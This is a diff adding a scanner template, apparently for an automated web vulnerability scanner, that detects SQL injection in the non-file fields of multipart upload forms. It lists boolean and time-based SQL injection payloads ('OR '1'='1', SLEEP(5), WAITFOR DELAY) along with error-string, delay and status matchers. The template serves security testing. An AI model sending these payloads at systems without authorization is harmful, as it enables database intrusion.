@@ -1,0 +1,38 @@
+id: sqli-multipart-form
+
+info:
+  name: 'SQL Injection via Multipart Form Data Parameters'
+  severity: 'high'
+  description: |
+    파일 업로드 폼의 비파일 필드(description, category, title 등)에
+    SQL 페이로드를 삽입하여 발생하는 SQLi 탐지.
+
+definition:
+  method: ['POST']
+  position: ['form_field', 'body']
+
+payloads:
+  - "test'"
+  - "test' OR '1'='1"
+  - "test' AND SLEEP(5)--"
+  - "'; WAITFOR DELAY '0:0:5'--"
+  - "test' AND 1=1--"
+  - "test' AND 1=2--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'unclosed quotation mark'
+      - 'syntax error'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
